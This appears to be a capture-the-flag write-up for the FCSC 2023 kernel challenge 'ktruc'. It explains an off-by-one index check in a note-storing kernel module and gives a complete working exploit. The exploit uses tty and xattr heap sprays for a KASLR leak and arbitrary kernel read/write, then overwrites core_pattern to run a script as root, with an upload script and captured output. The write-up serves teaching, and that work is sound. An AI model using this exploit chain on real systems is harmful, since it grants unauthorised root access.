@@ -1,0 +1,519 @@
+<pre class="article-toc">
+    ~ FCSC 2023 - ktruc ~
+
+    <span class="toc-rule">--[ Table of contents</span>
+      <span class="toc-num">1</span> - <a href="#the-note-taker">The note taker</a>
+      <span class="toc-num">2</span> - <a href="#the-off-by-one-logic-bug">The off by one logic bug</a>
+      <span class="toc-num">3</span> - <a href="#exploitation">Exploitation</a>
+      <span class="toc-num">3.1</span> - <a href="#kaslr-bypass-via-tty-object-heap-spray">Kaslr bypass via tty object heap spray</a>
+      <span class="toc-num">4</span> - <a href="#gaining-aar-and-aaw-via-xattr-object-heap-spray">Gaining AAR and AAW via xattr object heap spray</a>
+      <span class="toc-num">5</span> - <a href="#priviliege-escalation-core_pattern-overwrite">Priviliege escalation (core_pattern overwrite)</a>
+    <span class="toc-rule">~.~.~.~.~.~.~.~.~.~.~.~.~.~.~.~.~.~.~</span>
+</pre>
+
+<h3 id="the-note-taker">The note taker</h3>
+
+<p>This kernel module implements a storage system for notes, it manages a dynamically sized array (referred to as the banks) of data objects. Each object is defined by a fatptr struct, which simply holds a pointer to the allocated data and the size of that allocation, we can create notes with ioctl_create() by specifying a requested size, the kernel module allocates a new data buffer of that size on the heap using kmalloc. It then extends the banks array using krealloc to store the new object’s pointer and size, and increments the total count of stored items</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>struct fatptr {
+	void *data;
+	size_t size;
+};
+
+static long ioctl_create(const struct args_create __user *ptr)
+{
+	struct args_create args;
+	void *data;
+
+	if(copy_from_user(&amp;args, ptr, sizeof(args)))
+		return -EFAULT;
+
+	// Allocate a new buffer
+	data = kmalloc(args.size, GFP_KERNEL);
+	if(NULL == data)
+		return -ENOMEM;
+
+	// Push the new object
+	mutex_lock(&amp;lock);
+	banks = krealloc(banks, sizeof(*banks) * (count + 1), GFP_KERNEL);
+	banks[count] = (struct fatptr){
+		.data = data,
+		.size = args.size,
+	};
+	mutex_unlock(&amp;lock);
+
+	return count++;
+}
+
+static long ioctl_switch(const struct args_switch __user *ptr)
+{
+	struct args_switch args;
+
+	if(copy_from_user(&amp;args, ptr, sizeof(args)))
+		return -EFAULT;
+
+	if(args.index &gt; count)
+		return -EINVAL;
+
+	index = args.index;
+	return index;
+}
+
+</code></pre></div></div>
+
+<p>Because only 1 note can be processed at a time we use ioctl_switch() to change the current proccesed note by supplying an index</p>
+
+<p>We use mod_write() to write data directly into the heap buffer of the currently selected note, utilizing copy_from_user(), we use mod_read() to read data from the currently selected note’s buffer back into user space, using copy_to_user()</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>static ssize_t mod_write(struct file *file, const char __user *out, size_t size, loff_t *off)
+{
+	void *data;
+	size_t len;
+
+	int r = getData(&amp;data, &amp;len, *off, size);
+	if(0 != r)
+		return r;
+
+	if(copy_from_user(data, out, len))
+		return -EFAULT;
+
+	return len;
+}
+
+static ssize_t mod_read(struct file *file, char __user *out, size_t size, loff_t *off)
+{
+	void *data;
+	size_t len;
+
+	int r = getData(&amp;data, &amp;len, *off, size);
+	if(0 != r)
+		return r;
+
+	if(copy_to_user(out, data, len))
+		return -EFAULT;
+
+	return len;
+}
+</code></pre></div></div>
+
+<h3 id="the-off-by-one-logic-bug">The off by one logic bug</h3>
+
+<p>This kernel module maintains an array of fatptr structs which can be dynamically expanded using krealloc()</p>
+
+<p>In ioctl_switch(), we can select an object to interact with by providing an index, however there is a flawed check:</p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>if (args.index &gt; count)
+    return -EINVAL;
+</code></pre></div></div>
+
+<p>We can supply count as an idx which means we can access an out of bounds index which equals count (off by one error). Since arrays indexes in C are start from 0, selecting the index equal to count allows access to an object exactly one element out of bounds</p>
+
+<h3 id="exploitation">Exploitation</h3>
+
+<p>To weaponize this vulnerability, we must control what resides right at this count index.</p>
+
+<p>The linux kernel utilizes the SLUB allocator, which groups allocations inside different caches depending on their size (for example, kmalloc-512 for allocations up to 512 bytes, kmalloc-1024 for up to 1024 bytes)</p>
+
+<p>by spraying the heap with objects of our choice we can control what is placed after out controlled object</p>
+
+<h4 id="kaslr-bypass-via-tty-object-heap-spray">Kaslr bypass via tty object heap spray</h4>
+
+<p>By opening the /dev/ptmx device multiple times, we force the heap to allocate multiple tty related objects in the kmalloc-512 cache. The first two fields of these structures match the layout of the fatptr structure (a pointer followed by a size)</p>
+
+<p>By positioning the banks array immediately before a tty object, we use the off by one vulnerability to read the tty object’s data. This leaks kernel function pointers which leads to us defeating kaslr</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>void tty_spray_kmalloc512(int fd) {
+    int fds[0x400], i;
+
+    for (i = 0; i &lt; 0x30; i++)
+        fds[i] = open("/dev/ptmx", O_RDONLY | O_NOCTTY);
+
+    for (i = 0x2f; i &gt;= 0; i--)
+        close(fds[i]);
+
+    for (i = 0; i &lt; 0x20; i++)
+        create_entry(fd, 0x400);
+
+    for (i = 0; i &lt; 0x30; i++)
+        fds[i] = open("/dev/ptmx", O_RDONLY | O_NOCTTY);
+}
+
+int main() {
+    char buf[0x100];
+
+    int fd = open("/proc/pwnme", O_RDWR);
+    if (fd &lt; 0)
+        fatal("[-] failed to open /proc/pwnme\n");
+
+    tty_spray_kmalloc512(fd);
+
+    switch_entry(fd, 0x20);
+    pread(fd, buf, sizeof(buf), 0);
+
+    uint64_t kbase = *(uint64_t *)(buf + 0x50) - TTY_PORT_OPS_OFFSET; 
+
+    printf("[+] tty_port_ops @ 0x%lx\n", *(uint64_t *)(buf + 0x50));
+    printf("[+] kbase @ 0x%lx\n", kbase);
+    
+    [...]
+}
+
+0x7ffdd766bbd0: 0x0000000000000000      0x0000000000000000
+0x7ffdd766bbe0: 0x0000000000000000      0x0000000000000000
+0x7ffdd766bbf0: 0x0000000000000000      0x0000200000000000
+0x7ffdd766bc00: 0xffff88801f641650      0x0000000000000000
+0x7ffdd766bc10: 0xffff888005b67000      0x0000000000000000
+0x7ffdd766bc20: 0xffffffff824d3180      0x0000000000000000 &lt;-- buf + 0x50 (tty_port_ops)
+0x7ffdd766bc30: 0x0000000000000000      0x0000000000000000
+0x7ffdd766bc40: 0xffff88801f6416c0      0xffff88801f6416c0
+0x7ffdd766bc50: 0x0000000000000000      0xffff88801f6416d8
+0x7ffdd766bc60: 0xffff88801f6416d8      0x0000000000000000
+0x7ffdd766bc70: 0x0000000000000000      0x0000000000000000
+0x7ffdd766bc80: 0x0000000000000000      0x0000000000000000
+0x7ffdd766bc90: 0xffff88801f641710      0xffff88801f641710
+0x7ffdd766bca0: 0x0000000000000000      0x0000000000000000
+0x7ffdd766bcb0: 0xffff88801f641730      0xffff88801f641730
+0x7ffdd766bcc0: 0x0000000000000000      0x0000000000000000
+0x7ffdd766bcd0: 0x0000000000000000      0x0000000000000001
+0x7ffdd766bce0: 0x00007ffdd766bd28      0x0000000000401a1f
+0x7ffdd766bcf0: 0x0000000000000000      0x0000000000000000
+0x7ffdd766bd00: 0x0000000000000000      0x0000000000000000
+
+
+</code></pre></div></div>
+
+<h3 id="gaining-aar-and-aaw-via-xattr-object-heap-spray">Gaining AAR and AAW via xattr object heap spray</h3>
+
+<p>To gain AAR and AAW, we increase the banks array size so is is reallocated in the kmalloc-1024 cache and we spray the cache with fake fatptr objects via xattr, utilizing the off by one vuln, we are able to point the data pointer of the fake object into any address in the kernel space, and by using read and write operations we gain full leverage</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>void xattr_spray_kmalloc1024(int fd) {
+    char name[0x20];
+    char xattr_buf[0x3d8];
+    int i;
+
+    struct { void *data; size_t size; } fake = { .data = 0, .size = 0xffffffffffffffff };
+
+    memset(xattr_buf, 0, sizeof(xattr_buf));
+    memcpy(xattr_buf, &amp;fake, sizeof(fake));
+
+    for (i = 0; i &lt; 0x100; i++) {
+        snprintf(name, sizeof(name), "user.a%d", i);
+        setxattr("/tmp/f", name, xattr_buf, sizeof(xattr_buf), 0);
+    }
+
+    for (i = 0x2f; i &gt;= 0; i--) {
+        snprintf(name, sizeof(name), "user.a%d", i);
+        removexattr("/tmp/f", name);
+    }
+
+    for (i = 0; i &lt; 0x20; i++)
+        create_entry(fd, 0x400);
+
+    for (i = 0; i &lt; 0x100; i++) {
+        snprintf(name, sizeof(name), "user.b%d", i);
+        setxattr("/tmp/f", name, xattr_buf, sizeof(xattr_buf), 0);
+    }
+}
+
+int main() {
+    
+    [...]
+
+    mkdir("/tmp", 0777);
+    int tmp = open("/tmp/f", O_CREAT | O_RDWR, 0666);
+    if (tmp &lt; 0) fatal("[-] failed to create /tmp/f\n");
+    close(tmp);
+
+    xattr_spray_kmalloc1024(fd);
+
+    [...]
+}
+
+
+</code></pre></div></div>
+
+<h3 id="priviliege-escalation-core_pattern-overwrite">Priviliege escalation (core_pattern overwrite)</h3>
+
+<p>core_pattern is a system kernel parameter that defines the filename pattern and destination for core dump files generated when a process crashes</p>
+
+<p>When a program crashes, a core dump is written to disk to help debug the issue. core_pattern dictates what this file is named and where it is saved</p>
+
+<p>When a bar is the first character in core_pattern its behaviour changes, instead of writing the core dump to a standard file, the kernel executes the program specified after the pipe with absolute root privileges, passing the core dump data to that program’s standard input</p>
+
+<p>by overwriting core_pattern with our malicious script ‘/tmp/x’ and triggering a crash we can execute our own script with root privileges</p>
+
+<p>NOTE 1: after spraying the 1024 cache with xattr objects, the exact layout of the heap is not perfectly predictable. we know that the out of bounds index (0x40) overlaps with one of the fake fatptr objects, however the one bank index that overlaps with one of the fake fatptr objects is not 100% reliable, so we write a function that automatically finds that index</p>
+
+<p>NOTE 2: for our ease, we write a python script that automatically compiles and transfers the exploit to the VM and executes it</p>
+
+<p>~~~ inject.py ~~~</p>
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">from</span> <span class="n">pwn</span> <span class="kn">import</span> <span class="o">*</span>
+<span class="kn">from</span> <span class="n">base64</span> <span class="kn">import</span> <span class="o">*</span>
+<span class="kn">import</span> <span class="n">subprocess</span>
+
+<span class="nf">context</span><span class="p">(</span><span class="n">arch</span><span class="o">=</span><span class="sh">'</span><span class="s">amd64</span><span class="sh">'</span><span class="p">,</span> <span class="n">log_level</span><span class="o">=</span><span class="sh">'</span><span class="s">error</span><span class="sh">'</span><span class="p">)</span>
+
+<span class="k">def</span> <span class="nf">start</span><span class="p">():</span>
+    <span class="k">if</span> <span class="n">args</span><span class="p">.</span><span class="n">REMOTE</span><span class="p">:</span>
+        <span class="n">HOST</span><span class="p">,</span><span class="n">PORT</span> <span class="o">=</span> <span class="sh">'</span><span class="s">localhost</span><span class="sh">'</span><span class="p">,</span><span class="mi">4000</span>
+        <span class="n">io</span> <span class="o">=</span> <span class="nf">remote</span><span class="p">(</span><span class="n">HOST</span><span class="p">,</span> <span class="n">PORT</span><span class="p">)</span>
+        <span class="k">return</span> <span class="n">io</span>
+    <span class="k">else</span><span class="p">:</span>
+        <span class="nf">print</span><span class="p">(</span><span class="sa">f</span><span class="sh">'</span><span class="s">[+] starting VM...</span><span class="sh">'</span><span class="p">)</span>
+        <span class="n">io</span> <span class="o">=</span> <span class="nf">process</span><span class="p">(</span><span class="sh">'</span><span class="s">./run.sh</span><span class="sh">'</span><span class="p">)</span>
+        <span class="k">return</span> <span class="n">io</span>
+
+<span class="n">io</span> <span class="o">=</span> <span class="nf">start</span><span class="p">()</span>
+
+<span class="k">def</span> <span class="nf">compile_exploit</span><span class="p">():</span>
+    <span class="nf">print</span><span class="p">(</span><span class="sh">'</span><span class="s">[+] compiling exploit...</span><span class="sh">'</span><span class="p">)</span>
+    <span class="n">cmd</span> <span class="o">=</span> <span class="p">[</span><span class="sh">"</span><span class="s">musl-gcc</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">-static</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">-Os</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">exploit.c</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">-o</span><span class="sh">"</span><span class="p">,</span> <span class="sh">"</span><span class="s">exploit</span><span class="sh">"</span><span class="p">]</span> 
+    <span class="k">try</span><span class="p">:</span>
+        <span class="n">subprocess</span><span class="p">.</span><span class="nf">run</span><span class="p">(</span><span class="n">cmd</span><span class="p">,</span> <span class="n">check</span><span class="o">=</span><span class="bp">True</span><span class="p">,</span> <span class="n">stdout</span><span class="o">=</span><span class="n">subprocess</span><span class="p">.</span><span class="n">PIPE</span><span class="p">,</span> <span class="n">stderr</span><span class="o">=</span><span class="n">subprocess</span><span class="p">.</span><span class="n">PIPE</span><span class="p">)</span>
+        <span class="nf">print</span><span class="p">(</span><span class="sh">'</span><span class="s">[+] compilation successful</span><span class="sh">'</span><span class="p">)</span>
+    <span class="k">except</span> <span class="n">subprocess</span><span class="p">.</span><span class="n">CalledProcessError</span> <span class="k">as</span> <span class="n">e</span><span class="p">:</span>
+        <span class="nf">print</span><span class="p">(</span><span class="sh">'</span><span class="s">[+] compilation failed</span><span class="sh">'</span><span class="p">)</span>
+        <span class="nf">exit</span><span class="p">(</span><span class="mi">1</span><span class="p">)</span>
+
+<span class="k">def</span> <span class="nf">transfer_exploit</span><span class="p">():</span>
+    <span class="n">io</span><span class="p">.</span><span class="nf">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">$</span><span class="sh">'</span><span class="p">,</span> <span class="sa">b</span><span class="sh">'</span><span class="s">cd /tmp</span><span class="sh">'</span><span class="p">)</span>
+    <span class="k">with</span> <span class="nf">open</span><span class="p">(</span><span class="sh">'</span><span class="s">exploit</span><span class="sh">'</span><span class="p">,</span> <span class="sh">'</span><span class="s">rb</span><span class="sh">'</span><span class="p">)</span> <span class="k">as</span> <span class="n">f</span><span class="p">:</span>
+        <span class="n">exploit</span> <span class="o">=</span> <span class="n">f</span><span class="p">.</span><span class="nf">read</span><span class="p">()</span>
+    <span class="n">exploit_b32</span> <span class="o">=</span> <span class="nf">b32encode</span><span class="p">(</span><span class="n">exploit</span><span class="p">).</span><span class="nf">decode</span><span class="p">()</span>
+    <span class="n">progress</span> <span class="o">=</span> <span class="mi">0</span>
+    <span class="n">n</span> <span class="o">=</span> <span class="mh">0x300</span>
+
+    <span class="nf">print</span><span class="p">(</span><span class="sa">f</span><span class="sh">'</span><span class="s">[+] sending exploit (total: </span><span class="si">{</span><span class="nf">hex</span><span class="p">(</span><span class="nf">len</span><span class="p">(</span><span class="n">exploit_b32</span><span class="p">))</span><span class="si">}</span><span class="s"> bytes)...</span><span class="sh">'</span><span class="p">)</span>
+    <span class="k">for</span> <span class="n">s</span> <span class="ow">in</span> <span class="p">[</span><span class="n">exploit_b32</span><span class="p">[</span><span class="n">i</span><span class="p">:</span> <span class="n">i</span><span class="o">+</span><span class="n">n</span><span class="p">]</span> <span class="k">for</span> <span class="n">i</span> <span class="ow">in</span> <span class="nf">range</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span> <span class="nf">len</span><span class="p">(</span><span class="n">exploit_b32</span><span class="p">),</span> <span class="n">n</span><span class="p">)]:</span>
+        <span class="n">io</span><span class="p">.</span><span class="nf">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">$</span><span class="sh">'</span><span class="p">,</span> <span class="sa">f</span><span class="sh">'</span><span class="s">echo -n </span><span class="sh">"</span><span class="si">{</span><span class="n">s</span><span class="si">}</span><span class="sh">"</span><span class="s"> &gt;&gt; exploit.b32</span><span class="sh">'</span><span class="p">.</span><span class="nf">encode</span><span class="p">())</span>
+        <span class="n">progress</span> <span class="o">+=</span> <span class="nf">len</span><span class="p">(</span><span class="n">s</span><span class="p">)</span>
+
+    <span class="nf">print</span><span class="p">(</span><span class="sh">'</span><span class="s">[+] upload complete</span><span class="sh">'</span><span class="p">)</span>
+
+<span class="k">def</span> <span class="nf">run_exploit</span><span class="p">():</span>
+    <span class="n">io</span><span class="p">.</span><span class="nf">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">$</span><span class="sh">'</span><span class="p">,</span> <span class="sa">b</span><span class="sh">'</span><span class="s">base32 -d exploit.b32 &gt; exploit</span><span class="sh">'</span><span class="p">)</span>
+    <span class="n">io</span><span class="p">.</span><span class="nf">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">$</span><span class="sh">'</span><span class="p">,</span> <span class="sa">b</span><span class="sh">'</span><span class="s">chmod +x ./exploit</span><span class="sh">'</span><span class="p">)</span>
+    <span class="n">io</span><span class="p">.</span><span class="nf">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">$</span><span class="sh">'</span><span class="p">,</span> <span class="sa">b</span><span class="sh">'</span><span class="s">./exploit</span><span class="sh">'</span><span class="p">)</span>
+    <span class="n">io</span><span class="p">.</span><span class="nf">interactive</span><span class="p">()</span>
+
+<span class="nf">compile_exploit</span><span class="p">()</span>
+<span class="nf">transfer_exploit</span><span class="p">()</span>
+<span class="nf">run_exploit</span><span class="p">()</span>
+</code></pre></div></div>
+
+<p>~~~ exploit.c ~~~</p>
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>#include &lt;stdio.h&gt;
+#include &lt;stdlib.h&gt;
+#include &lt;string.h&gt;
+#include &lt;stdint.h&gt;
+#include &lt;unistd.h&gt;
+#include &lt;fcntl.h&gt;
+#include &lt;sys/ioctl.h&gt;
+#include &lt;sys/xattr.h&gt;
+#include &lt;sys/stat.h&gt;
+#include &lt;signal.h&gt;
+
+struct args_create { size_t size; };
+struct args_switch { long index; };
+
+#define IOCTL_CREATE _IOW('p', 0, struct args_create)
+#define IOCTL_SWITCH _IOW('p', 1, struct args_switch)
+
+#define INIT_TASK_OFFSET 0x201b580
+#define TTY_PORT_OPS_OFFSET 0x14d3180
+#define TASK_TASKS_OFFSET 0x8b8
+#define OOB_IDX 0x40
+#define CORE_PATTERN_OFFSET  0x2249260
+
+static int overlapping_idx = -1;
+
+void fatal(const char *msg) {
+    perror(msg);
+    exit(EXIT_FAILURE);
+}
+
+long create_entry(int fd, size_t size) {
+    struct args_create args = { .size = size };
+    return ioctl(fd, IOCTL_CREATE, &amp;args);
+}
+
+void switch_entry(int fd, long n) {
+    struct args_switch args = { .index = n };
+    ioctl(fd, IOCTL_SWITCH, &amp;args);
+}
+
+void tty_spray_kmalloc512(int fd) {
+    int fds[0x400], i;
+
+    for (i = 0; i &lt; 0x30; i++)
+        fds[i] = open("/dev/ptmx", O_RDONLY | O_NOCTTY);
+
+    for (i = 0x2f; i &gt;= 0; i--)
+        close(fds[i]);
+
+    for (i = 0; i &lt; 0x20; i++)
+        create_entry(fd, 0x400);
+
+    for (i = 0; i &lt; 0x30; i++)
+        fds[i] = open("/dev/ptmx", O_RDONLY | O_NOCTTY);
+}
+
+void xattr_spray_kmalloc1024(int fd) {
+    char name[0x20];
+    char xattr_buf[0x3d8];
+    int i;
+
+    struct { void *data; size_t size; } fake = { .data = 0, .size = 0xffffffffffffffff };
+
+    memset(xattr_buf, 0, sizeof(xattr_buf));
+    memcpy(xattr_buf, &amp;fake, sizeof(fake));
+
+    for (i = 0; i &lt; 0x100; i++) {
+        snprintf(name, sizeof(name), "user.a%d", i);
+        setxattr("/tmp/f", name, xattr_buf, sizeof(xattr_buf), 0);
+    }
+
+    for (i = 0x2f; i &gt;= 0; i--) {
+        snprintf(name, sizeof(name), "user.a%d", i);
+        removexattr("/tmp/f", name);
+    }
+
+    for (i = 0; i &lt; 0x20; i++)
+        create_entry(fd, 0x400);
+
+    for (i = 0; i &lt; 0x100; i++) {
+        snprintf(name, sizeof(name), "user.b%d", i);
+        setxattr("/tmp/f", name, xattr_buf, sizeof(xattr_buf), 0);
+    }
+}
+
+int find_overlapping_idx(int fd, uint64_t kbase) {
+    uint64_t test_addr = kbase + INIT_TASK_OFFSET;
+
+    for (int i = 0x20; i &lt; OOB_IDX; i++) {
+        struct { void *data; size_t size; } fp = {
+            .data = (void *)test_addr,
+            .size = 0xffffffffffffffff
+        };
+
+        switch_entry(fd, i);
+        pwrite(fd, &amp;fp, sizeof(fp), 0);
+
+        switch_entry(fd, OOB_IDX);
+        uint64_t val = 0;
+        ssize_t n = pread(fd, &amp;val, 8, 0);
+
+        if (n == 8 &amp;&amp; val &gt; 0 &amp;&amp; val &lt; 0x100000) { 
+            uint64_t next = 0;
+            struct { void *data; size_t size; } fp2 = {
+                .data = (void *)(test_addr + TASK_TASKS_OFFSET),
+                .size = 0xffffffffffffffff
+            };
+            switch_entry(fd, i);
+            pwrite(fd, &amp;fp2, sizeof(fp2), 0);
+            switch_entry(fd, OOB_IDX);
+            pread(fd, &amp;next, 8, 0);
+
+            if ((next &gt;&gt; 48) == 0xffff) {
+                printf("[+] overlapping idx = 0x%x\n", i); 
+                return i;
+            }
+        }
+    }
+    return -1;
+}
+
+void kread(int fd, uint64_t addr, void *out, size_t len) {
+    struct { void *data; size_t size; } fp = { (void *)addr, 0xffffffffffffffff };
+    switch_entry(fd, overlapping_idx);
+    pwrite(fd, &amp;fp, sizeof(fp), 0);
+    switch_entry(fd, OOB_IDX);
+    pread(fd, out, len, 0);
+}
+
+void kwrite(int fd, uint64_t addr, void *in, size_t len) {
+    struct { void *data; size_t size; } fp = { (void*)addr, 0xffffffffffffffff };
+    switch_entry(fd, overlapping_idx);
+    pwrite(fd, &amp;fp, sizeof(fp), 0);
+    switch_entry(fd, OOB_IDX);
+    pwrite(fd, in, len, 0);
+}
+
+void privesc(int fd, uint64_t kbase) { 
+    int f = open("/tmp/x", O_CREAT | O_WRONLY | O_TRUNC, 0777);
+    if (f &lt; 0) 
+        fatal("open /tmp/x");
+    
+    const char *script = "#!/bin/sh\ncp /dev/vda /tmp/flag\nchmod 666 /tmp/flag\n";
+    write(f, script, strlen(script));
+    close(f);
+    chmod("/tmp/x", 0777);
+
+    // overwrite core_pattern with |/tmp/x
+    char fake_core_pattern[] = "|/tmp/x\x00";
+    kwrite(fd, kbase + CORE_PATTERN_OFFSET, fake_core_pattern, sizeof(fake_core_pattern));
+
+    char verify[16] = { 0 };
+    kread(fd, kbase + CORE_PATTERN_OFFSET, verify, sizeof(verify));
+    printf("[+] new core_pattern: %s\n", verify);
+
+    // crashing a program causes core_pattern to trigger
+    printf("[+] triggering core_pattern by crashing the program...\n");
+    raise(SIGSEGV);
+    // cat /tmp/flag
+}
+
+int main(void) {
+    char buf[0x100];
+
+    int fd = open("/proc/pwnme", O_RDWR);
+    if (fd &lt; 0)
+        fatal("[-] failed to open /proc/pwnme\n");
+
+    // STAGE 1: KASLR leak via spraying tty objects in kmalloc-512
+    tty_spray_kmalloc512(fd);
+
+    switch_entry(fd, 0x20);
+    pread(fd, buf, sizeof(buf), 0);
+
+    uint64_t kbase = *(uint64_t *)(buf + 0x50) - TTY_PORT_OPS_OFFSET; 
+
+    printf("[+] tty_port_ops @ 0x%lx\n", *(uint64_t *)(buf + 0x50));
+    printf("[+] kbase @ 0x%lx\n", kbase); 
+
+    // kbase sanity check (exploit is not 100% reliable)
+    if ((kbase &amp; 0xfff) != 0)
+        fatal("[-] invalid kbase\n");
+
+    // STAGE 2: AAR/AAW via xattr spray in kmalloc-1024
+    mkdir("/tmp", 0777);
+    int tmp = open("/tmp/f", O_CREAT | O_RDWR, 0666);
+    if (tmp &lt; 0) fatal("[-] failed to create /tmp/f\n");
+    close(tmp);
+
+    xattr_spray_kmalloc1024(fd);
+
+    overlapping_idx = find_overlapping_idx(fd, kbase);
+    if (overlapping_idx &lt; 0)
+        fatal("[-] could not find overlapping_idx\n");
+
+    // STAGE 3: core_pattern overwrite → privilege escalation
+    privesc(fd, kbase);
+    return 0;
+}
+</code></pre></div></div>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>[+] compiling exploit...
+[+] compilation successful
+[+] sending exploit (total: 0x12d10 bytes)...
+[+] upload complete
+./exploit
+[+] tty_port_ops @ 0xffffffff8b6d3180
+[+] kbase @ 0xffffffff8a200000
+[+] overlapping idx = 0x20
+[+] new core_pattern: |/tmp/x
+[+] triggering core_pattern by crashing the program...
+Segmentation fault (core dumped)
+$ \x1b[6n$ cat /tmp/flag
+cat /tmp/flag
+FCSC{f6173432ba45f29c4db15b4b43841e949291c26ffd761f786d7eb5300049c262}\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00$                                                                            \x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00$         \x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00$                                       \x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00$                 \x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00$                                                                                       \x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00$                                                                                           \x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00$ \x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00$                                                                                                       \x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00$                                                                                           \x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00$                                                                                       \x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00$ \x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00$                                                                                           $ \x1b[6n$
+</code></pre></div></div>
